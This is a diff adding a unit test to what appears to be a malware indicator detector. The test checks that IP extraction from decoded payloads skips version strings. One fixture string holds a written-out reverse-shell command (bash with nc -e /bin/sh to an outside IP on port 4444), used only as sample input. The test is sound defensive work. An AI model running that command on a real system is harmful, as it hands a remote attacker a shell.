@@ -72,3 +72,16 @@ test('DecoderIoc.pattern: rejects invalid severity', () => {
     assert.equal(ctx.DecoderIoc.pattern('https://x.invalid/', sev).severity, sev);
   }
 });
+test('decoded payload indicators: a version is not an address', () => {
+  const ctx = loadModules(detectorModules);
+  const d = new ctx.EncodedContentDetector();
+  const text = '[["Chromium","140.0.7339.127"],["Not=A?Brand","24.0.0.0"]] version="1.2.3.4" ModuleVersion=\'2.0.1.5\' beacon 203.0.113.9 and 45.33.2.17';
+  const ips = host(d._extractIOCsFromDecoded(new TextEncoder().encode(text)).filter(i => i.type === 'IP Address').map(i => i.url)).sort();
+  assert.deepEqual(ips, ['203.0.113.9', '45.33.2.17']);
+  // A flag, or a word that only ends in "version", hides nothing; a `v` on
+  // the number and an identifier ending in Version do.
+  const t2 = "bash -c 'nc -v 45.33.32.156 4444 -e /bin/sh'\nconversion 198.51.100.7\nsubversion 198.51.100.8\n"
+    + 'v1.2.3.4 server_version=5.6.7.8 FileVersion: "9.8.7.6" assemblyVersion=\'4.3.2.1\' VERSION 2.2.2.3\n';
+  const ips2 = host(d._extractIOCsFromDecoded(new TextEncoder().encode(t2)).filter(i => i.type === 'IP Address').map(i => i.url)).sort();
+  assert.deepEqual(ips2, ['198.51.100.7', '198.51.100.8', '45.33.32.156']);
+});
